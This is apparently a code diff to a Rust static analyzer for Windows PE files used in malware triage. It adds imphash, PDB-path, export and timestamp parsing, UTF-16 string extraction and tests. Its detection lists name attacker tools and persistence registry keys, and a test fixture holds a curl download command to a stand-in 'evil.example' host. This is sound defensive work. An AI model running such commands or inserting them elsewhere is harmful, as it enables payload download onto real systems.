@@ -1,8 +1,10 @@
 use std::collections::HashSet;
 use std::fs;
 use std::path::Path;
+use std::time::{SystemTime, UNIX_EPOCH};
 
-use crate::crypto::{hash_file_sha256_md5, shannon_entropy, verify_authenticode, SignatureInfo, TrustStatus};
+use crate::redact::Redactor;
+use crate::crypto::{hash_file_sha256_md5, md5_bytes, shannon_entropy, verify_authenticode, SignatureInfo, TrustStatus};
 
 #[derive(Clone, Debug)]
 pub struct PeSectionInfo {
@@ -17,6 +19,19 @@ pub struct PeSectionInfo {
     pub executable: bool,
     pub is_rwx: bool,
     pub is_high_entropy: bool,
+}
+
+impl PeReport {
+    pub fn redact_pii(&mut self) {
+        let redactor = Redactor::from_environment();
+        // The addresses are evidence from the file, not details of this machine, so they stay
+        self.file_path = redactor.names(&self.file_path);
+        self.pdb_path = redactor.names(&self.pdb_path);
+        self.export_name = redactor.names(&self.export_name);
+        for list in [&mut self.ioc_reg_paths, &mut self.ioc_commands] {
+            list.iter_mut().for_each(|s| *s = redactor.names(s));
+        }
+    }
 }
 
 impl PeSectionInfo {
@@ -39,13 +54,18 @@ pub struct FlaggedImport {
 }
 
 #[derive(Clone, Debug)]
-#[allow(dead_code)]
 pub struct PeReport {
     pub file_path: String,
     pub file_name: String,
     pub file_size: u64,
     pub sha256: String,
     pub md5: String,
+    pub imphash: String,
+    pub compile_timestamp: u32,
+    pub compile_utc: String,
+    pub pdb_path: String,
+    pub export_count: u32,
+    pub export_name: String,
     pub overall_entropy: f32,
     pub signature: SignatureInfo,
     pub is_valid_pe: bool,
@@ -53,8 +73,6 @@ pub struct PeReport {
     pub arch: &'static str,
     pub subsystem: &'static str,
     pub is_dll: bool,
-    pub entry_point_rva: u32,
-    pub compile_timestamp: u32,
     pub has_aslr: bool,
     pub has_high_entropy_va: bool,
     pub has_dep: bool,
@@ -76,7 +94,7 @@ pub struct PeReport {
     pub risk_notes: Vec<String>,
 }
 
-/// Runs full static PE/COFF forensic analysis, CNG hashing, Authenticode check, entropy, imports & IOC scan.
+/// Hashes the file, checks its signature and parses it as a PE image.
 pub fn analyze_pe_file(path: &str) -> PeReport {
     let file_name = Path::new(path)
         .file_name()
@@ -160,7 +178,8 @@ pub fn parse_pe_bytes(
     let coff_off = pe_off + 4;
     let machine = read_u16(data, coff_off).unwrap_or(0);
     let num_sections = read_u16(data, coff_off + 2).unwrap_or(0) as usize;
-    let compile_ts = read_u32(data, coff_off + 4).unwrap_or(0);
+    let compile_timestamp = read_u32(data, coff_off + 4).unwrap_or(0);
+    let compile_utc = format_unix_utc(compile_timestamp);
     let opt_size = read_u16(data, coff_off + 16).unwrap_or(0) as usize;
     let coff_chars = read_u16(data, coff_off + 18).unwrap_or(0);
 
@@ -176,7 +195,6 @@ pub fn parse_pe_bytes(
     let opt_off = coff_off + 20;
     let opt_magic = read_u16(data, opt_off).unwrap_or(0);
     let is_pe32_plus = opt_magic == 0x20B;
-    let entry_point_rva = read_u32(data, opt_off + 16).unwrap_or(0);
     let subsystem_code = read_u16(data, opt_off + 68).unwrap_or(0);
     let dll_chars = read_u16(data, opt_off + 70).unwrap_or(0);
 
@@ -197,6 +215,11 @@ pub fn parse_pe_bytes(
 
     let dd_off = if is_pe32_plus { opt_off + 112 } else { opt_off + 96 };
     let num_rva = read_u32(data, dd_off.saturating_sub(4)).unwrap_or(0) as usize;
+    let export_rva = if num_rva > 0 {
+        read_u32(data, dd_off).unwrap_or(0)
+    } else {
+        0
+    };
     let import_rva = if num_rva > 1 {
         read_u32(data, dd_off + 8).unwrap_or(0)
     } else {
@@ -206,6 +229,14 @@ pub fn parse_pe_bytes(
         read_u32(data, dd_off + 36).unwrap_or(0)
     } else {
         0
+    };
+    let (debug_rva, debug_size) = if num_rva > 6 {
+        (
+            read_u32(data, dd_off + 48).unwrap_or(0),
+            read_u32(data, dd_off + 52).unwrap_or(0),
+        )
+    } else {
+        (0, 0)
     };
 
     // Parse Section Table
@@ -252,9 +283,13 @@ pub fn parse_pe_bytes(
         });
     }
 
-    // Parse Import Directory Table
-    let (imported_dll_count, imported_api_count, flagged_imports) =
+    // Parse Import Directory Table + compute Mandiant-standard Imphash
+    let (imported_dll_count, imported_api_count, flagged_imports, imphash) =
         parse_imports(data, &sections, import_rva, is_pe32_plus);
+
+    // Parse Export Directory & CodeView RSDS PDB debug path
+    let (export_count, export_name) = parse_exports(data, &sections, export_rva);
+    let pdb_path = parse_pdb_path(data, &sections, debug_rva, debug_size);
 
     // Compute PE Overlay (appended data after last raw section, excluding Authenticode cert directory)
     let max_sec_end = sections
@@ -273,7 +308,7 @@ pub fn parse_pe_bytes(
         0.0
     };
 
-    let rule_hits: Vec<String> = crate::rules::match_rules_on_bytes(&data[..data.len().min(4 * 1024 * 1024)])
+    let rule_hits: Vec<String> = crate::rules::match_rules_on_bytes(data)
         .into_iter()
         .map(|(r, ev)| format!("{} ({}): {}", r.id, r.mitre, ev))
         .collect();
@@ -284,6 +319,12 @@ pub fn parse_pe_bytes(
         file_size,
         sha256,
         md5,
+        imphash,
+        compile_timestamp,
+        compile_utc,
+        pdb_path,
+        export_count,
+        export_name,
         overall_entropy,
         signature,
         is_valid_pe: true,
@@ -291,8 +332,6 @@ pub fn parse_pe_bytes(
         arch,
         subsystem,
         is_dll,
-        entry_point_rva,
-        compile_timestamp: compile_ts,
         has_aslr,
         has_high_entropy_va,
         has_dep,
@@ -324,7 +363,7 @@ fn rva_to_offset(sections: &[PeSectionInfo], rva: u32) -> Option<usize> {
         if rva >= s.virtual_addr && rva < s.virtual_addr.saturating_add(span) {
             let delta = rva - s.virtual_addr;
             if delta < s.raw_size {
-                return Some((s.raw_offset + delta) as usize);
+                return Some(s.raw_offset as usize + delta as usize);
             }
         }
     }
@@ -336,17 +375,18 @@ fn parse_imports(
     sections: &[PeSectionInfo],
     import_rva: u32,
     is_pe32_plus: bool,
-) -> (usize, usize, Vec<FlaggedImport>) {
+) -> (usize, usize, Vec<FlaggedImport>, String) {
     let mut dll_count = 0usize;
     let mut api_count = 0usize;
     let mut flagged = Vec::new();
     let mut seen_flagged: HashSet<String> = HashSet::new();
+    let mut imphash_tokens: Vec<String> = Vec::new();
 
     if import_rva == 0 {
-        return (0, 0, flagged);
+        return (0, 0, flagged, String::new());
     }
     let Some(mut desc_off) = rva_to_offset(sections, import_rva) else {
-        return (0, 0, flagged);
+        return (0, 0, flagged, String::new());
     };
 
     for _ in 0..256 {
@@ -368,6 +408,7 @@ fn parse_imports(
             continue;
         }
         dll_count += 1;
+        let dll_stem = imphash_dll_stem(&dll_name);
 
         let thunk_rva = if orig_first_thunk != 0 {
             orig_first_thunk
@@ -400,11 +441,14 @@ fn parse_imports(
                 (val & (1u64 << 31)) != 0
             };
             if is_ordinal {
+                let ord = (val & 0xFFFF) as u16;
+                imphash_tokens.push(format!("{}.ord{}", dll_stem, ord));
                 continue;
             }
             let hint_rva = (val & 0x7FFF_FFFF) as u32;
             if let Some(h_off) = rva_to_offset(sections, hint_rva) {
                 if let Some(api_name) = read_cstr(data, h_off + 2, 128) {
+                    imphash_tokens.push(format!("{}.{}", dll_stem, api_name.to_ascii_lowercase()));
                     if let Some((cap, sev)) = classify_sensitive_api(&api_name) {
                         if seen_flagged.insert(api_name.clone()) {
                             flagged.push(FlaggedImport {
@@ -427,7 +471,110 @@ fn parse_imports(
             .then_with(|| a.api.cmp(&b.api))
     });
 
-    (dll_count, api_count, flagged)
+    let imphash = compute_imphash_from_tokens(&imphash_tokens);
+    (dll_count, api_count, flagged, imphash)
+}
+
+fn imphash_dll_stem(dll: &str) -> String {
+    let low = dll.to_ascii_lowercase();
+    low.strip_suffix(".dll")
+        .or_else(|| low.strip_suffix(".ocx"))
+        .or_else(|| low.strip_suffix(".sys"))
+        .unwrap_or(&low)
+        .to_string()
+}
+
+pub fn compute_imphash_from_tokens(tokens: &[String]) -> String {
+    if tokens.is_empty() {
+        return String::new();
+    }
+    let joined = tokens.join(",");
+    md5_bytes(joined.as_bytes()).unwrap_or_default()
+}
+
+fn parse_exports(data: &[u8], sections: &[PeSectionInfo], export_rva: u32) -> (u32, String) {
+    if export_rva == 0 {
+        return (0, String::new());
+    }
+    let Some(off) = rva_to_offset(sections, export_rva) else {
+        return (0, String::new());
+    };
+    if off + 40 > data.len() {
+        return (0, String::new());
+    }
+    let name_rva = read_u32(data, off + 12).unwrap_or(0);
+    let num_funcs = read_u32(data, off + 20).unwrap_or(0);
+    let num_names = read_u32(data, off + 24).unwrap_or(0);
+    let export_name = rva_to_offset(sections, name_rva)
+        .and_then(|o| read_cstr(data, o, 128))
+        .unwrap_or_default();
+    (num_funcs.max(num_names), export_name)
+}
+
+fn parse_pdb_path(data: &[u8], sections: &[PeSectionInfo], debug_rva: u32, debug_size: u32) -> String {
+    if debug_rva == 0 || debug_size < 28 {
+        return String::new();
+    }
+    let Some(base_off) = rva_to_offset(sections, debug_rva) else {
+        return String::new();
+    };
+    let count = ((debug_size as usize) / 28).min(16);
+    for i in 0..count {
+        let entry_off = base_off + i * 28;
+        if entry_off + 28 > data.len() {
+            break;
+        }
+        let dbg_type = read_u32(data, entry_off + 12).unwrap_or(0);
+        let size_of_data = read_u32(data, entry_off + 16).unwrap_or(0) as usize;
+        let addr_of_raw = read_u32(data, entry_off + 20).unwrap_or(0);
+        let ptr_to_raw = read_u32(data, entry_off + 24).unwrap_or(0) as usize;
+        if dbg_type != 2 || size_of_data < 25 {
+            continue;
+        }
+        let raw_off = if ptr_to_raw > 0 && ptr_to_raw + 25 <= data.len() {
+            ptr_to_raw
+        } else if let Some(o) = rva_to_offset(sections, addr_of_raw) {
+            o
+        } else {
+            continue;
+        };
+        if let Some(pdb) = extract_rsds_pdb(data, raw_off, size_of_data) {
+            return pdb;
+        }
+    }
+    String::new()
+}
+
+pub fn extract_rsds_pdb(data: &[u8], offset: usize, size: usize) -> Option<String> {
+    if offset + 25 > data.len() || &data[offset..offset + 4] != b"RSDS" {
+        return None;
+    }
+    let max_len = size.saturating_sub(24).min(512);
+    read_cstr(data, offset + 24, max_len)
+}
+
+/// Formats a 32-bit Unix epoch COFF `TimeDateStamp` as UTC `YYYY-MM-DD HH:MM UTC` without crates.
+pub fn format_unix_utc(ts: u32) -> String {
+    if ts == 0 {
+        return String::from("0 (Stripped / Reproducible)");
+    }
+    let secs = ts as i64;
+    let days = secs.div_euclid(86_400);
+    let rem = secs.rem_euclid(86_400);
+    let hour = rem / 3600;
+    let min = (rem % 3600) / 60;
+    // Howard Hinnant civil_from_days algorithm (days since 1970-01-01)
+    let z = days + 719_468;
+    let era = if z >= 0 { z } else { z - 146_096 } / 146_097;
+    let doe = (z - era * 146_097) as u64;
+    let yoe = (doe - doe / 1460 + doe / 36_524 - doe / 146_096) / 365;
+    let y = yoe as i64 + era * 400;
+    let doy = doe - (365 * yoe + yoe / 4 - yoe / 100);
+    let mp = (5 * doy + 2) / 153;
+    let d = doy - (153 * mp + 2) / 5 + 1;
+    let m = if mp < 10 { mp + 3 } else { mp - 9 };
+    let year = y + if m <= 2 { 1 } else { 0 };
+    format!("{:04}-{:02}-{:02} {:02}:{:02} UTC", year, m, d, hour, min)
 }
 
 fn sev_rank(s: &str) -> u8 {
@@ -438,7 +585,7 @@ fn sev_rank(s: &str) -> u8 {
     }
 }
 
-/// Identifies security-sensitive Win32 APIs commonly audited during malware triage & white-hat review.
+/// Windows APIs worth noting when a program imports them.
 pub fn classify_sensitive_api(api: &str) -> Option<(&'static str, &'static str)> {
     let base = api.trim_end_matches(&['A', 'W'][..]);
     match base {
@@ -471,73 +618,105 @@ pub fn classify_sensitive_api(api: &str) -> Option<(&'static str, &'static str)>
     }
 }
 
+/// Pulls URLs, addresses, registry paths and commands out of the ASCII and UTF-16 strings in `data`.
 fn extract_string_iocs(data: &[u8], report: &mut PeReport) {
-    let mut urls: HashSet<String> = HashSet::new();
-    let mut ips: HashSet<String> = HashSet::new();
-    let mut regs: HashSet<String> = HashSet::new();
-    let mut cmds: HashSet<String> = HashSet::new();
+    let mut found = StringIocs::default();
+    for text in ascii_strings(data).chain(utf16_strings(data)) {
+        found.add(text.trim());
+    }
+    let sorted = |set: HashSet<String>| {
+        let mut list: Vec<String> = set.into_iter().collect();
+        list.sort();
+        list
+    };
+    report.ioc_urls = sorted(found.urls);
+    report.ioc_ips = sorted(found.ips);
+    report.ioc_reg_paths = sorted(found.registry);
+    report.ioc_commands = sorted(found.commands);
+}
 
-    let mut i = 0usize;
-    let n = data.len();
-    while i < n {
-        if is_printable_ascii(data[i]) {
-            let start = i;
-            while i < n && is_printable_ascii(data[i]) && (i - start) < 220 {
-                i += 1;
-            }
-            if i - start >= 7 {
-                if let Ok(s) = std::str::from_utf8(&data[start..i]) {
-                    let trimmed = s.trim();
-                    let low = trimmed.to_ascii_lowercase();
+const MIN_STRING_LEN: usize = 7;
 
-                    if (low.starts_with("http://") || low.starts_with("https://"))
-                        && trimmed.len() >= 12
-                        && urls.len() < 20
-                    {
-                        let clean: String = trimmed
-                            .chars()
-                            .take_while(|c| !c.is_whitespace() && *c != '"' && *c != '\'' && *c != '<' && *c != '>')
-                            .collect();
-                        if clean.len() >= 12 && !clean.contains("schemas.microsoft.com") && !clean.contains("www.w3.org") {
-                            urls.insert(clean);
-                        }
-                    } else if (low.contains("currentversion\\run")
-                        || low.contains("currentcontrolset\\services")
-                        || low.contains("image file execution options")
-                        || low.contains("windows defender\\exclusions"))
-                        && regs.len() < 15
-                    {
-                        regs.insert(trimmed.to_string());
-                    } else if (low.contains("powershell")
-                        || low.contains("cmd.exe /c")
-                        || low.contains("vssadmin")
-                        || low.contains("certutil")
-                        || low.contains("mshta")
-                        || low.contains("schtasks")
-                        || low.contains("bcdedit"))
-                        && cmds.len() < 15
-                    {
-                        cmds.insert(trimmed.to_string());
-                    } else if ips.len() < 15 {
-                        if let Some(ip) = extract_ipv4_token(trimmed) {
-                            ips.insert(ip);
-                        }
-                    }
+fn ascii_strings(data: &[u8]) -> impl Iterator<Item = String> + '_ {
+    data.split(|&b| !is_printable_ascii(b))
+        .filter(|run| run.len() >= MIN_STRING_LEN)
+        .map(|run| String::from_utf8_lossy(run).into_owned())
+}
+
+fn utf16_strings(data: &[u8]) -> impl Iterator<Item = String> + '_ {
+    // Strings may start at even or odd offsets
+    (0..2usize).flat_map(move |start| {
+        let mut chars = data.get(start..).unwrap_or(&[]).chunks_exact(2);
+        std::iter::from_fn(move || loop {
+            let mut run = String::new();
+            let mut ended = true;
+            for pair in chars.by_ref() {
+                if pair[1] == 0 && is_printable_ascii(pair[0]) {
+                    run.push(pair[0] as char);
+                } else {
+                    ended = false;
+                    break;
                 }
             }
-        } else {
-            i += 1;
+            if run.len() >= MIN_STRING_LEN {
+                return Some(run);
+            }
+            if ended {
+                return None;
+            }
+        })
+    })
+}
+
+#[derive(Default)]
+struct StringIocs {
+    urls: HashSet<String>,
+    ips: HashSet<String>,
+    registry: HashSet<String>,
+    commands: HashSet<String>,
+}
+
+impl StringIocs {
+    fn add(&mut self, text: &str) {
+        const REGISTRY: [&str; 4] = [
+            "currentversion\\run",
+            "currentcontrolset\\services",
+            "image file execution options",
+            "windows defender\\exclusions",
+        ];
+        const COMMANDS: [&str; 7] = [
+            "powershell", "cmd.exe /c", "vssadmin", "certutil", "mshta", "schtasks", "bcdedit",
+        ];
+        // Long strings are cut for display; the interesting part is kept
+        let excerpt = |from: usize| text.chars().skip(from).take(220).collect::<String>();
+        let lower = text.to_ascii_lowercase();
+
+        // A URL is often in the middle of a command, so look for all of them first
+        for scheme in ["http://", "https://"] {
+            for (start, _) in lower.match_indices(scheme) {
+                let url: String = text[start..]
+                    .chars()
+                    .take_while(|c| !c.is_whitespace() && !"\"'<>".contains(*c))
+                    .take(220)
+                    .collect();
+                let boilerplate = ["schemas.microsoft.com", "www.w3.org"].iter().any(|s| url.contains(s));
+                if url.len() >= 12 && !boilerplate && self.urls.len() < 20 {
+                    self.urls.insert(url);
+                }
+            }
+        }
+        if let Some(at) = REGISTRY.iter().find_map(|key| lower.find(key)) {
+            if self.registry.len() < 15 {
+                self.registry.insert(excerpt(at.saturating_sub(60)));
+            }
+        } else if let Some(at) = COMMANDS.iter().find_map(|cmd| lower.find(cmd)) {
+            if self.commands.len() < 15 {
+                self.commands.insert(excerpt(at.saturating_sub(20)));
+            }
+        } else if self.ips.len() < 15 {
+            self.ips.extend(extract_ipv4_token(text));
         }
     }
-
-    report.ioc_urls = urls.into_iter().collect();
-    report.ioc_ips = ips.into_iter().collect();
-    report.ioc_reg_paths = regs.into_iter().collect();
-    report.ioc_commands = cmds.into_iter().collect();
-    report.ioc_urls.sort();
-    report.ioc_ips.sort();
-    report.ioc_reg_paths.sort();
-    report.ioc_commands.sort();
 }
 
 #[inline]
@@ -573,6 +752,7 @@ fn extract_ipv4_token(s: &str) -> Option<String> {
 
 fn finalize_risk_notes(r: &mut PeReport) {
     if !r.is_valid_pe {
+        r.risk_notes.extend(r.error_note.iter().map(|reason| format!("WARN: {}", reason)));
         return;
     }
     match r.signature.status {
@@ -588,6 +768,21 @@ fn finalize_risk_notes(r: &mut PeReport) {
     }
     if !r.has_aslr || !r.has_dep {
         r.risk_notes.push("MEDIUM: Missing modern exploit mitigation (ASLR or DEP disabled)".into());
+    }
+    if r.compile_timestamp > 0 {
+        let now_unix = SystemTime::now()
+            .duration_since(UNIX_EPOCH)
+            .map(|d| d.as_secs())
+            .unwrap_or(0);
+        // Flag pre-1995 or future-dated COFF TimeDateStamp (common timestomping / deterministic hash artifact)
+        if r.compile_timestamp < 788_918_400
+            || (now_unix > 0 && (r.compile_timestamp as u64) > now_unix.saturating_add(86_400 * 30))
+        {
+            r.risk_notes.push(format!(
+                "INFO: Unusual COFF compile timestamp ({}) — reproducible build hash or timestomping (T1070.006)",
+                r.compile_utc
+            ));
+        }
     }
     if r.overlay_bytes > 4096 {
         r.risk_notes.push(format!(
@@ -624,6 +819,12 @@ fn empty_report(
         file_size,
         sha256,
         md5,
+        imphash: String::new(),
+        compile_timestamp: 0,
+        compile_utc: String::from("N/A"),
+        pdb_path: String::new(),
+        export_count: 0,
+        export_name: String::new(),
         overall_entropy: 0.0,
         signature,
         is_valid_pe: false,
@@ -631,8 +832,6 @@ fn empty_report(
         arch: "N/A",
         subsystem: "N/A",
         is_dll: false,
-        entry_point_rva: 0,
-        compile_timestamp: 0,
         has_aslr: false,
         has_high_entropy_va: false,
         has_dep: false,
@@ -683,4 +882,72 @@ fn read_cstr(b: &[u8], off: usize, max_len: usize) -> Option<String> {
         return None;
     }
     Some(String::from_utf8_lossy(&slice[..end]).into_owned())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn iocs(data: &[u8]) -> PeReport {
+        let unsigned = SignatureInfo {
+            status: TrustStatus::Unsigned,
+            signer: String::new(),
+        };
+        parse_pe_bytes("x", "x", data.len() as u64, data, String::new(), String::new(), unsigned)
+    }
+
+    #[test]
+    fn finds_iocs_inside_longer_and_utf16_strings() {
+        let r = iocs(b"\0cmd.exe /c curl http://evil.example/a.exe -o x\0");
+        assert_eq!(r.ioc_urls, ["http://evil.example/a.exe"]);
+        assert_eq!(r.ioc_commands.len(), 1);
+
+        for pad in [0, 1] {
+            let mut data = vec![1u8; 3 + pad];
+            data.extend("https://c2.example/beacon".encode_utf16().flat_map(u16::to_le_bytes));
+            data.extend([0, 0]);
+            assert_eq!(iocs(&data).ioc_urls, ["https://c2.example/beacon"], "pad {pad}");
+        }
+    }
+
+    #[test]
+    fn survives_malformed_headers() {
+        // A header full of 0xFF pushes every offset and size to its limit
+        for pe_offset in [64u32, 0x7FFF_FFFF, u32::MAX] {
+            for fill in [0x00, 0xFF, 0x7F] {
+                let mut data = vec![fill; 2048];
+                data[..2].copy_from_slice(b"MZ");
+                data[0x3C..0x40].copy_from_slice(&pe_offset.to_le_bytes());
+                data[64..68].copy_from_slice(b"PE\0\0");
+                iocs(&data);
+                iocs(&data[..100]);
+            }
+        }
+    }
+
+    #[test]
+    fn computes_mandiant_imphash_timestamp_and_rsds_pdb() {
+        let tokens = vec![
+            format!("{}.{}", imphash_dll_stem("KERNEL32.dll"), "virtualalloc"),
+            format!("{}.{}", imphash_dll_stem("ntdll.DLL"), "ntunmapviewofsection"),
+        ];
+        let ih = compute_imphash_from_tokens(&tokens);
+        assert_eq!(ih.len(), 32);
+        assert_eq!(
+            ih,
+            md5_bytes(b"kernel32.virtualalloc,ntdll.ntunmapviewofsection").unwrap()
+        );
+
+        assert_eq!(format_unix_utc(1_700_000_000), "2023-11-14 22:13 UTC");
+        assert_eq!(format_unix_utc(0), "0 (Stripped / Reproducible)");
+
+        let mut cv = Vec::new();
+        cv.extend_from_slice(b"RSDS");
+        cv.extend_from_slice(&[0u8; 20]); // 16-byte GUID + 4-byte age
+        cv.extend_from_slice(b"C:\\build\\payload\\release\\agent.pdb\0");
+        assert_eq!(
+            extract_rsds_pdb(&cv, 0, cv.len()).as_deref(),
+            Some(r"C:\build\payload\release\agent.pdb")
+        );
+    }
 }
